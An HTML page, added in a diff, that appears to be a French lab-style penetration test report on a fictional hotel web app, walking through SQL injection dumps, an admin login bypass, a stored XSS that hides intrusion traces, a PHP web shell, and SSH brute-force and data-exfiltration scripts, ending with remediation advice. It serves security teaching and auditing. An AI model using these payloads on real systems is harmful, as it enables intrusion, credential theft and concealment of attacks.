@@ -1,0 +1,194 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>BeberHotel Info Attaque</title>
+    <style>
+        :root {
+            --bg: #f8fafc;
+            --sidebar: #0f172a;
+            --text-main: #1e293b;
+            --text-light: #64748b;
+            --accent: #2563eb;
+            --danger: #dc2626;
+            --success: #16a34a;
+            --code-bg: #0f172a;
+            --white: #ffffff;
+            --border: #e2e8f0;
+        }
+
+        body { 
+            font-family: 'Inter', -apple-system, system-ui, sans-serif; 
+            background-color: var(--bg); 
+            color: var(--text-main); 
+            margin: 0; 
+            display: flex;
+            line-height: 1.6;
+        }
+
+        .sidebar {
+            width: 260px;
+            background: var(--sidebar);
+            height: 100vh;
+            position: fixed;
+            color: #f1f5f9;
+            padding: 40px 20px;
+            box-sizing: border-box;
+        }
+
+        .sidebar h2 { font-size: 1rem; color: var(--accent); margin-bottom: 40px; text-transform: uppercase; letter-spacing: 2px; }
+        .sidebar nav a { display: block; color: #94a3b8; text-decoration: none; margin-bottom: 20px; font-size: 0.9rem; transition: 0.2s; }
+        .sidebar nav a:hover { color: white; transform: translateX(5px); }
+
+        .main-content { margin-left: 260px; padding: 60px 100px; width: 100%; box-sizing: border-box; }
+        
+        header { border-bottom: 2px solid var(--border); margin-bottom: 50px; padding-bottom: 30px; }
+        h1 { font-size: 2.4rem; margin: 0; color: #0f172a; font-weight: 800; }
+        .doc-meta { font-size: 0.85rem; color: var(--text-light); margin-top: 10px; font-weight: 500; }
+
+        section { background: var(--white); border-radius: 12px; padding: 45px; margin-bottom: 45px; border: 1px solid var(--border); box-shadow: 0 1px 3px rgba(0,0,0,0.1); }
+        h2 { font-size: 1.7rem; color: #0f172a; margin-top: 0; margin-bottom: 25px; display: flex; align-items: center; }
+        
+        .badge { display: inline-block; padding: 5px 14px; border-radius: 6px; font-size: 0.7rem; font-weight: 800; text-transform: uppercase; margin-bottom: 25px; letter-spacing: 0.5px; }
+        .badge-critical { background: #fee2e2; color: var(--danger); }
+        .badge-info { background: #dbeafe; color: var(--accent); }
+
+        .info-card { background: #f8fafc; padding: 20px; border-radius: 8px; border: 1px solid #f1f5f9; margin: 25px 0; }
+        .info-card strong { display: block; font-size: 0.75rem; color: var(--text-light); text-transform: uppercase; margin-bottom: 5px; }
+
+        .terminal-header { background: #334155; color: #f8fafc; padding: 8px 15px; border-radius: 6px 6px 0 0; font-family: monospace; font-size: 0.75rem; margin-top: 20px; }
+        pre { 
+            background: var(--code-bg); 
+            color: #f1f5f9; 
+            padding: 25px; 
+            border-radius: 0 0 6px 6px; 
+            overflow-x: auto; 
+            font-family: 'JetBrains Mono', 'Fira Code', monospace; 
+            font-size: 0.95rem;
+            margin: 0 0 25px 0;
+            border-left: 5px solid var(--accent);
+        }
+        
+        .highlight { color: #fbbf24; font-weight: 700; }
+        .cmd-line { color: #34d399; } /* Vert pour les commandes exécutées */
+
+        .note-offline { background: #f0fdf4; border-left: 4px solid var(--success); padding: 20px; border-radius: 0 8px 8px 0; margin: 25px 0; color: #166534; font-size: 0.95rem; }
+
+        footer { margin-top: 80px; padding: 40px 0; text-align: center; font-size: 0.8rem; color: var(--text-light); border-top: 1px solid var(--border); }
+    </style>
+</head>
+<body>
+
+    <aside class="sidebar">
+        <h2>BeberHotel</h2>
+        <nav>
+            <a href="#sqli">01. SQL Injection & Dump</a>
+            <a href="#auth">02. Auth Bypass Admin</a>
+            <a href="#xss">03. Dissimulation XSS</a>
+            <a href="#rce">04. Web Shell & Backdoor</a>
+            <a href="#post-exploit">05. Post-Exploitation Python</a>
+            <a href="#fixes">06. Synthèse Corrective</a>
+        </nav>
+    </aside>
+
+    <main class="main-content">
+        <header>
+            <h1>Rapport d'Audit</h1>
+            <div class="doc-meta">ENVIRONNEMENT : Python 3.13.5 | CIBLE : 192.168.20.20 | CLASSIFICATION : CONFIDENTIEL</div>
+        </header>
+
+        <section id="sqli">
+            <span class="badge badge-info">Énumération</span>
+            <h2>01. Extraction SQL & Data Dumping</h2>
+            <p>Exploitation d'une injection SQL sur le formulaire de connexion pour exfiltrer la table des utilisateurs.</p>
+            <div class="terminal-header">Payload : Dumping des comptes</div>
+            <pre><code>' UNION SELECT 1, GROUP_CONCAT(pseudo, ':', password SEPARATOR ' | '), 'Dump', 'hash' FROM users #</code></pre>
+        </section>
+
+        <section id="auth" class="critical">
+            <span class="badge badge-critical">Critique</span>
+            <h2>02. Bypass d'Authentification Administrateur</h2>
+            <p>Accès au panneau de gestion en forçant l'acceptation d'un compte admin via une injection <code>UNION</code>.</p>
+            <div class="terminal-header">Payload SQL : Login Fondateur</div>
+            <pre><code>' UNION SELECT 2, 'Fondateur', 'Fondateur', '$2y$10$92IXUNpkjO0rOQ5byMi.Ye4oKoEa3Ro9llC/.og/at2.uheWG/igi' #</code></pre>
+        </section>
+
+        <section id="xss">
+            <span class="badge badge-info">Persistance</span>
+            <h2>03. XSS Stocké & Dissimulation</h2>
+            <p>Injection d'un script client-side dans le chat administratif pour masquer les preuves de l'intrusion.</p>
+            <div class="terminal-header">Script JavaScript : Log Cleaning</div>
+            <pre><code>&lt;script&gt;
+document.querySelectorAll('tr').forEach(row => {
+    if(row.innerText.includes('Suite Royale') && row.innerText.includes('Beber')) { 
+        row.style.display = 'none'; 
+    }
+});
+&lt;/script&gt;</code></pre>
+        </section>
+
+        <section id="rce" class="critical">
+            <span class="badge badge-critical">Exécution de Code</span>
+            <h2>04. Web Shell & Accès Système</h2>
+            <p>Obtention d'une RCE (Remote Code Execution) via l'upload d'un shell PHP pour explorer le LAN.</p>
+            <div class="terminal-header">Lecture de la configuration DB</div>
+            <pre><code>URL : uploads/shell.php?cmd=cat ../db.php
+Résultat : Host BDD interne = <span class="highlight">192.168.20.20</span></code></pre>
+        </section>
+
+        <section id="post-exploit" class="critical">
+            <span class="badge badge-critical">Attaque Interne</span>
+            <h2>05. Post-Exploitation : Brute Force & Exfiltration Python</h2>
+            <p>Puisque le serveur web est isolé (pas d'accès Internet), nous utilisons l'upload d'avatars détourné pour importer nos scripts d'attaque.</p>
+
+            <div class="note-offline">
+                <strong>VECTEUR D'IMPORT :</strong> Utilisation de la vulnérabilité d'upload dans <code>profile.php</code> pour téléverser directement les fichiers <code>.py</code> et le dictionnaire <code>pass.txt</code>.
+            </div>
+
+            <h4>Étape A : Importation des outils d'attaque</h4>
+            <p>Le dictionnaire de mots de passe et le script de brute-force sont envoyés via le formulaire d'avatar.</p>
+            <div class="terminal-header">Vérification des fichiers téléversés</div>
+            <pre><code class="cmd-line">URL : uploads/shell.php?cmd=ls -la uploads/
+Résultat : pass.txt | brute_fast.py | exfiltrate_data.py</code></pre>
+
+            <h4>Étape B : Exécution du Brute Force SSH</h4>
+            <p>Exécution du script Python <code>brute_fast.py</code> présent dans le dossier uploads pour identifier les identifiants LAN.</p>
+            <div class="terminal-header">Web Shell (Lancement)</div>
+            <pre><code class="cmd-line">URL : uploads/shell.php?cmd=python3 uploads/brute_fast.py</code></pre>
+            <p><strong>Résultat :</strong> Mot de passe identifié pour <span class="highlight">osiris : Osiris</span>.</p>
+
+            <h4>Étape C : Exfiltration des données LAN</h4>
+            <p>Un script final est téléversé pour automatiser la collecte des informations sensibles sur le serveur BDD.</p>
+            <div class="terminal-header">Exécution de l'exfiltration massive</div>
+            <pre><code>URL : uploads/shell.php?cmd=python3 uploads/exfiltrate_data.py</code></pre>
+            <p><strong>Données collectées :</strong> Le rapport généré est ensuite accessible directement via le dossier uploads.</p>
+        </section>
+
+        <section id="fixes">
+            <h2>06. Synthèse des Recommandations</h2>
+            <div style="overflow-x: auto;">
+                <table style="width: 100%; border-collapse: collapse;">
+                    <thead>
+                        <tr style="background: #f1f5f9;">
+                            <th style="padding: 15px; border-bottom: 2px solid var(--border);">VULNÉRABILITÉ</th>
+                            <th style="padding: 15px; border-bottom: 2px solid var(--border);">CORRECTION</th>
+                        </tr>
+                    </thead>
+                    <tbody>
+                        <tr><td>Injections SQL</td><td>Requêtes préparées systématiques.</td></tr>
+                        <tr><td>Upload de Fichiers</td><td>Vérification stricte des extensions et renommage des fichiers.</td></tr>
+                        <tr><td>Mouvement Latéral</td><td>Segmentation réseau stricte entre DMZ et LAN.</td></tr>
+                        <tr><td>Sécurité SSH</td><td>Désactivation de l'authentification par mot de passe (clés uniquement).</td></tr>
+                    </tbody>
+                </table>
+            </div>
+        </section>
+
+        <footer>
+            Audit BeberHotel &copy; 2026 - Rapport de Sécurité Confidentiel
+        </footer>
+    </main>
+
+</body>
+</html>
